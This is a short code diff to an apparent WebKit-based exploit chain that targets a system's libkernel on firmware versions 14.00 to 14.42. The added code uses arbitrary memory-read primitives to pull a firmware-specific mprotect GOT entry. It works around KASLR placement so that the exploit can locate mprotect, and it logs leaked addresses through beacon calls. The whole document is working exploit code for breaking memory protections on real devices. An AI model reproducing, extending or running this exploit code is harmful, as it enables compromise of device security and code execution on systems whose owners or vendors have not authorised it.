@@ -404,7 +404,29 @@ function resolve_kernel(module) {
   };
   const cluster14 = clusterAround(14 * 8);
   const clusterErrno = clusterAround(0x2950);
-  const lkEntries = clusterErrno.length ? clusterErrno : cluster14;
+  let lkEntries = clusterErrno.length ? clusterErrno : cluster14;
+  // Direct mprotect GOT slot read. The value-gap cluster above drops every
+  // GOT value that falls inside [module+0x4000000, module+0x7380000) (the
+  // WebKit image window); when KASLR places libkernel numerically inside that
+  // window, the errno-anchored cluster is empty (cE=0), the 14 dot-char
+  // fallback lands on an unrelated 293-entry cluster, and the mpSlot entry is
+  // lost -> NO_MPROTECT_ENTRY (observed on retail 14.42, 1 of 3 launches:
+  // errno=0x82c81b890, module=0x82559c000). The slot number is a fixed
+  // per-firmware GOT offset, so read its value straight from the already
+  // scanned GOT page and add it back when the cluster does not carry it. The
+  // normal (cluster carries the slot) path is unchanged.
+  const fwMpSlot = (GOT_FW === '14.00' || GOT_FW === '14.10') ? 0x33b8 : (GOT_FW === '14.40' || GOT_FW === '14.42') ? 0x33d0 : 346 * 8 + 1323 * 8;
+  let mpDirect = 0;
+  if (fwMpSlot >= 0x3000 && fwMpSlot < 0x4000) mpDirect = read_qword(gotPage3, fwMpSlot - 0x3000);
+  else if (fwMpSlot >= 0x2000 && fwMpSlot < 0x3000) mpDirect = read_qword(gotPage2, fwMpSlot - 0x2000);
+  else if (fwMpSlot < 0x1000) mpDirect = read_qword(gotPage0, fwMpSlot);
+  const mpDirectOk = in_lib(mpDirect);
+  const mpInCluster = lkEntries.some((e) => e.slot === fwMpSlot);
+  if (mpDirectOk && !mpInCluster) lkEntries = lkEntries.concat([{ slot: fwMpSlot, value: mpDirect }]);
+  beacon(
+    'LK-MPENTRY',
+    `slot=0x${fwMpSlot.toString(16)}|val=0x${hex64(mpDirect)}|inlib=${mpDirectOk ? 1 : 0}|inCluster=${mpInCluster ? 1 : 0}|n=${lkEntries.length}`,
+  );
   const lk_entry = lkEntries.length ? lkEntries[0].value : 0;
   const lj_delta = longjmp_fn - setjmp_fn;
   beacon(
